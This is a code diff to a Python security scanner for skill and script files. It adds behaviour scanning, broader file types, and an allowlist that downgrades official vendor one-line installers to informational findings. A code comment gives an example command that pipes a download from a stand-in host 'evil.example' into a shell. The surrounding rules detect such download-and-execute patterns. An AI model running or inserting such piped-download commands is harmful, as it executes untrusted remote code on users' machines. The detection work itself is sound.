@@ -27,11 +27,12 @@ import urllib.request
 
 # Import scanner engine (same directory)
 sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+from behaviors import scan_behavior
 from scanner import scan, PATTERNS, SEVERITY_SCORE, file_context, VERSION
 
 SCAN_EXTENSIONS = {
     '.py', '.js', '.ts', '.mjs', '.cjs', '.jsx', '.tsx',
-    '.sh', '.bash', '.zsh',
+    '.sh', '.bash', '.zsh', '.ps1', '.bat', '.cmd', '.pl', '.php', '.lua',
     '.md', '.txt', '.yaml', '.yml', '.json', '.toml',
     '.rb', '.go', '.rs', '.java', '.kt', '.swift',
     '.skill', '.prompt', '.mdc',
@@ -80,6 +81,8 @@ def scan_structure(content, filename, in_skill=False):
             out.append(_finding('MEDIUM', 'bidi_text', 'Bidirectional Control Characters',
                                 'Text may display in a different order than it is read', n,
                                 _BIDI.sub(lambda c: '<U+%04X>' % ord(c.group(0)), line)))
+    for sev, fid, name, desc, n, matched in scan_behavior(content, filename):
+        out.append(_finding(sev, fid, name, desc, n, matched, lines[n - 1]))
     is_prompt = base == 'skill.md' or (base.endswith('.md') and '/commands/' in
                                        '/' + filename.replace(os.sep, '/').lower())
     if not is_prompt:
@@ -118,10 +121,26 @@ def scan_structure(content, filename, in_skill=False):
     return out, info
 
 
+# The vendor's own one-line installer, spelled exactly as the vendor documents it. A look-alike host
+# or another path on the same host does not match.
+_VENDOR = re.compile(
+    r'https://(?:astral\.sh/(?:uv|ruff)/(?:[\d.]+/)?install\.(?:sh|ps1)|bun\.(?:sh|com)/install|deno\.land/(?:x/)?install(?:/install)?\.sh|'
+    r'sh\.rustup\.rs|get\.docker\.com|raw\.githubusercontent\.com/Homebrew/install/(?:HEAD|master|main)/install\.sh|get\.pnpm\.io/install\.sh|'
+    r'raw\.githubusercontent\.com/nvm-sh/nvm/v[\d.]+/install\.sh|install\.python-poetry\.org|claude\.ai/install\.(?:sh|ps1)|get\.scoop\.sh|'
+    r'community\.chocolatey\.org/install\.ps1|ollama\.com/install\.sh|foundry\.paradigm\.xyz|fly\.io/install\.sh|'
+    r'deb\.nodesource\.com/setup_[\w.]+|cursor\.com/install|mise\.run|starship\.rs/install\.sh|hf\.co/cli/install\.sh|cli\.stripe\.com/install\.sh|cli\.sentry\.dev/install|resend\.com/install\.sh)/?$')
+
+
+def _vendor_installer(finding, line):
+    urls = re.findall(r'https?://[^\s\'"`<>)|;]+', line)
+    # Every download on the line must be accounted for: `curl <vendor> | sh; curl evil.example | sh`.
+    fetches = len(re.findall(r'\b(?:curl|wget|iwr|irm|Invoke-\w+|DownloadString)\b', line, re.I))
+    return (finding['id'] == 'download_execute' and bool(urls) and fetches <= len(urls)
+            and all(_VENDOR.match(u) for u in urls))
+
+
 def _merge(result, scored, info):
     """Add structural findings and restore the engine's invariants (order, level, score)."""
-    if not scored and not info:
-        return result
     points = {'CRITICAL': 25, 'HIGH': 15, 'MEDIUM': 8, 'LOW': 3}
     result['findings'] = sorted(result['findings'] + scored,
                                 key=lambda f: (SEVERITY_ORDER.get(f['severity'], 9), f['line']))
@@ -140,16 +159,27 @@ def scan_file(filepath, relpath=None, in_skill=False):
             content = f.read(1_000_000)  # 1MB limit
     except (IOError, OSError):
         return None
-
-    scored, info = scan_structure(content, relpath or filepath, in_skill)
-    result = _merge(scan(content), scored, info)
+    result = scan_text(content, relpath or os.path.basename(filepath), in_skill)
     result['file'] = filepath
+    return result
+
+
+def scan_text(content, relpath, in_skill=False):
+    """Everything known about one file's text: line rules, whole-file behavior, structure, context."""
+    scored, info = scan_structure(content, relpath, in_skill)
+    result = scan(content)
+    lines = content.split('\n')
+    for f in [f for f in result['findings'] + scored if _vendor_installer(f, lines[min(f['line'], len(lines)) - 1])]:
+        info.append(dict(f, severity='INFO', id='vendor_installer', name='Vendor Installer',
+                         description="Pipes the vendor's own installer into a shell"))
+        (scored if f in scored else result['findings']).remove(f)
+    result = _merge(result, scored, info)
     # What a finding MEANS depends on where it lives. A piped installer in a README and a
     # shell-out in a test harness are expected there and are not defects in the software being
     # scanned. Labelled, never dropped — the caller decides what to do with a documentation hit.
     # Judged on the path INSIDE the scanned tree: a checkout that happens to live under a
     # directory called tests/ or examples/ used to have every finding waved through.
-    result['file_context'] = context_of(relpath or os.path.basename(filepath), in_skill)
+    result['file_context'] = context_of(relpath, in_skill)
     if any(f['id'] == 'hidden_unicode' for f in scored):
         result['file_context'] = 'production'  # there is no innocent file for this one
     return result
@@ -217,7 +247,7 @@ def scan_directory(dirpath, min_severity='low'):
     return results, files_read
 
 
-STRUCTURE_INFO = {'load_time_command', 'broad_tools'}
+STRUCTURE_INFO = {'vendor_installer', 'load_time_command', 'broad_tools'}
 
 MAX_TARBALL = 200 * 1024 * 1024
 
